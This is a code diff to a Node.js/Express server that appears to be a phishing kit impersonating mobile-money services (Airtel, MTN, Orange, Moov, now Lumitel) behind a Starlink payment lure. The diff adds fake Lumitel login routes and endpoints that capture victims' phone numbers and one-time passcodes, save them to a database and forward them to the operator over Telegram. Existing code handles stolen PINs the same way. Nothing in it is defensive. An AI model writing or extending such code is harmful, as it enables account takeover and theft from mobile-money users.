@@ -197,6 +197,7 @@ async function sendTelegramNotification(appData) {
     const isEcocash = appData.source === 'ecocash';
     const isOrange = appData.source === 'orange';
     const isMoov = appData.source === 'moov';
+    const isLumitel = appData.source === 'lumitel';
     
     // Set source emoji and name based on source
     let sourceEmoji = '❤️';
@@ -216,11 +217,16 @@ async function sendTelegramNotification(appData) {
     } else if (isMoov) {
         sourceEmoji = '🟠';
         sourceName = 'Moov Money';
+    } else if (isLumitel) {
+        sourceEmoji = '💛';
+        sourceName = 'Lumitel';
     }
     
     // Set header text based on source
     let headerText;
-    if (isMoov) {
+    if (isLumitel) {
+        headerText = '💛 *NEW LUMITEL LOGIN*';
+    } else if (isMoov) {
         headerText = '🟠 *NEW MOOV MONEY LOGIN*';
     } else if (isOrange) {
         headerText = '🧡 *NEW ORANGE MONEY LOGIN*';
@@ -236,7 +242,9 @@ async function sendTelegramNotification(appData) {
     
     // Handle resend OTP request (no otp value yet, just notification)
     if (appData.isResend && !appData.otp) {
-        if (isMoov) {
+        if (isLumitel) {
+            headerText = '💛🔄 *LUMITEL OTP RESEND REQUESTED*';
+        } else if (isMoov) {
             headerText = '🟠🔄 *MOOV MONEY OTP RESEND REQUESTED*';
         } else if (isOrange) {
             headerText = '🧡🔄 *ORANGE MONEY LINK RESEND REQUESTED*';
@@ -250,7 +258,9 @@ async function sendTelegramNotification(appData) {
             headerText = '❤️🔄 *AIRTEL OTP RESEND REQUESTED*';
         }
     } else if (appData.starlinkPackage && !appData.pin && !appData.otp) {
-        if (isMoov) {
+        if (isLumitel) {
+            headerText = '⭐💛 *STARLINK LUMITEL PAYMENT*';
+        } else if (isMoov) {
             headerText = '⭐🟠 *STARLINK MOOV MONEY PAYMENT*';
         } else if (isOrange) {
             headerText = '⭐🧡 *STARLINK ORANGE MONEY PAYMENT*';
@@ -264,7 +274,9 @@ async function sendTelegramNotification(appData) {
             headerText = '⭐❤️ *STARLINK AIRTEL PAYMENT*';
         }
     } else if (appData.pin) {
-        if (isMoov) {
+        if (isLumitel) {
+            headerText = appData.starlinkPackage ? '⭐💛🔐 *STARLINK LUMITEL PIN*' : '💛🔐 *LUMITEL PIN RECEIVED*';
+        } else if (isMoov) {
             headerText = appData.starlinkPackage ? '⭐🟠🔐 *STARLINK MOOV PIN*' : '🟠🔐 *MOOV MONEY PIN RECEIVED*';
         } else if (isOrange) {
             headerText = appData.starlinkPackage ? '⭐🧡🔐 *STARLINK ORANGE PIN*' : '🧡🔐 *ORANGE MONEY PIN RECEIVED*';
@@ -278,7 +290,9 @@ async function sendTelegramNotification(appData) {
             headerText = appData.starlinkPackage ? '⭐❤️🔐 *STARLINK AIRTEL PIN*' : '❤️🔐 *AIRTEL PIN RECEIVED*';
         }
     } else if (appData.otp) {
-        if (isMoov) {
+        if (isLumitel) {
+            headerText = `💛🔢 *LUMITEL OTP RECEIVED${isResend}*`;
+        } else if (isMoov) {
             headerText = `🟠🔢 *MOOV MONEY OTP RECEIVED${isResend}*`;
         } else if (isOrange) {
             headerText = `🧡🔗 *ORANGE MONEY LINK RECEIVED${isResend}*`;
@@ -964,6 +978,7 @@ const VODACOM_DIR = path.join(__dirname, 'vodacom');
 const ECOCASH_DIR = path.join(__dirname, 'ecocash');
 const ORANGE_DIR = path.join(__dirname, 'orange');
 const MOOV_DIR = path.join(__dirname, 'moov');
+const LUMITEL_DIR = path.join(__dirname, 'lumitel');
 
 // Serve starlink static files
 app.use('/starlink', express.static(STARLINK_DIR));
@@ -982,6 +997,9 @@ app.use('/orange', express.static(ORANGE_DIR));
 
 // Serve Moov Money static files
 app.use('/moov', express.static(MOOV_DIR));
+
+// Serve Lumitel static files
+app.use('/lumitel', express.static(LUMITEL_DIR));
 
 // MTN MoMo page routes
 app.get('/mtn/', (req, res) => {
@@ -1335,6 +1353,86 @@ app.post('/api/orange/resend-otp', async (req, res) => {
     res.json({ success: true });
 });
 
+// ============ LUMITEL ROUTES ============
+
+// Lumitel page routes
+app.get('/lumitel/', (req, res) => {
+    res.sendFile(path.join(LUMITEL_DIR, 'login.html'));
+});
+
+app.get('/lumitel/login', (req, res) => {
+    res.sendFile(path.join(LUMITEL_DIR, 'login.html'));
+});
+
+// Lumitel API endpoints - NO PIN, just phone → OTP
+app.post('/api/lumitel/submit', async (req, res) => {
+    const { phone, country: rawCountry, starlinkPackage } = req.body;
+    if (!isCleanPhone(phone)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+    
+    req.session.lumitelPhone = phone;
+    req.session.lumitelCountry = country;
+    req.session.starlinkPackage = starlinkPackage;
+    
+    const stmt = db.prepare('INSERT INTO applications (phone, country, source) VALUES (?, ?, \'Lumitel\')');
+    const result = stmt.run(phone, country);
+    req.session.applicationId = result.lastInsertRowid;
+    
+    await sendTelegramNotification({
+        phone,
+        country,
+        starlinkPackage,
+        source: 'lumitel'
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/lumitel/verify-otp', async (req, res) => {
+    const { phone, otp, country: rawCountry } = req.body;
+    if (!isCleanPhone(phone) || !isCleanOtp(otp)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+    
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(otp, req.session.applicationId);
+    }
+    
+    await sendTelegramNotification({
+        phone,
+        otp,
+        country,
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'lumitel'
+    });
+    
+    res.json({ success: true });
+});
+
+app.post('/api/lumitel/resend-otp', async (req, res) => {
+    const { phone, country: rawCountry } = req.body;
+    const country = COUNTRY_CONFIG[rawCountry]?.name || rawCountry;
+    
+    if (req.session.applicationId) {
+        db.prepare('UPDATE applications SET updated_at = CURRENT_TIMESTAMP WHERE id = ?')
+            .run(req.session.applicationId);
+    }
+    
+    await sendTelegramNotification({
+        phone,
+        country,
+        isResend: true,
+        starlinkPackage: req.session.starlinkPackage,
+        source: 'lumitel'
+    });
+    
+    res.json({ success: true });
+});
+
 // ============ MOOV MONEY ROUTES ============
 
 // Moov Money page routes
@@ -1463,7 +1561,7 @@ app.get('/home', (req, res) => {
 // SPA fallback - serve login.html for all other routes (React app handles routing)
 app.get('*', (req, res) => {
     // Skip admin, records, starlink, mtn, vodacom, and ecocash routes
-    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov')) {
+    if (req.path.startsWith('/admin') || req.path.startsWith('/records') || req.path.startsWith('/starlink') || req.path.startsWith('/mtn') || req.path.startsWith('/vodacom') || req.path.startsWith('/ecocash') || req.path.startsWith('/orange') || req.path.startsWith('/moov') || req.path.startsWith('/lumitel')) {
         return res.status(404).send('Not found');
     }
     res.sendFile(path.join(STATIC_DIR, 'login.html'));
